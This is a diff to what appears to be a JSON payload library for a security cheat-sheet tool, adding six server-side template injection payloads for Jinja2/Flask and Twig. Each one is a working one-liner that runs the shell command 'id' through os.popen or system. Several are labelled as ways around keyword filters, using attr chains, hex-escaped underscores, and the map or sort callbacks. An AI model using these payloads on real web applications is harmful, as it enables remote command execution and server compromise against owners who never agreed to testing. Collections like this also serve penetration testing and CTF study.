@@ -169,6 +169,95 @@
       "vars": [],
       "risk": "attack",
       "source": "PortSwigger Web Security Academy"
+    },
+    {
+      "id": "ssti-jinja-request-globals",
+      "title": "Flask request 全局链",
+      "category": "Python 系",
+      "code": "{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}",
+      "desc": "从 request 对象回溯到内置函数并导入 os，不依赖 config 或 lipsum。",
+      "tags": [
+        "ssti",
+        "jinja2",
+        "flask"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "ssti-jinja-config-class",
+      "title": "config 类回溯执行",
+      "category": "Python 系",
+      "code": "{{config.__class__.__init__.__globals__['os'].popen('id').read()}}",
+      "desc": "config 被过滤时可从类初始化函数取全局命名空间，常见于 CTF 与 Flask 实战。",
+      "tags": [
+        "ssti",
+        "jinja2"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "ssti-jinja-url-for",
+      "title": "url_for 全局链",
+      "category": "Python 系",
+      "code": "{{url_for.__globals__['os'].popen('id').read()}}",
+      "desc": "url_for 是 Flask 模板内置函数，同样能拿到 os 模块，适合 cycler、lipsum 被禁时。",
+      "tags": [
+        "ssti",
+        "jinja2",
+        "flask"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "ssti-jinja-attr-bypass",
+      "title": "attr 与十六进制下划线绕过",
+      "category": "Python 系",
+      "code": "{{request|attr('application')|attr('\\x5f\\x5fglobals\\x5f\\x5f')|attr('\\x5f\\x5fgetitem\\x5f\\x5f')('__builtins__')|attr('__getitem__')('__import__')('os')|attr('popen')('id')|attr('read')()}}",
+      "desc": "用 attr 过滤器与十六进制下划线绕过对 __globals__、__class__ 等关键字的静态匹配。",
+      "tags": [
+        "ssti",
+        "jinja2",
+        "bypass"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "ssti-twig-map",
+      "title": "Twig map 回调执行",
+      "category": "PHP 系",
+      "code": "{{['id']|map('system')|join}}",
+      "desc": "Twig 的 map 过滤器接受回调函数名，短小且常绕过只过滤 exec、system( 的规则。",
+      "tags": [
+        "ssti",
+        "twig",
+        "php"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
+    },
+    {
+      "id": "ssti-twig-sort",
+      "title": "Twig sort 回调执行",
+      "category": "PHP 系",
+      "code": "{{['id',1]|sort('system')|join}}",
+      "desc": "sort 过滤器同样接受回调，map 被禁用时可用；Twig 2/3 环境需确认版本。",
+      "tags": [
+        "ssti",
+        "twig",
+        "php"
+      ],
+      "vars": [],
+      "risk": "attack",
+      "source": "PayloadsAllTheThings"
     }
   ]
 }
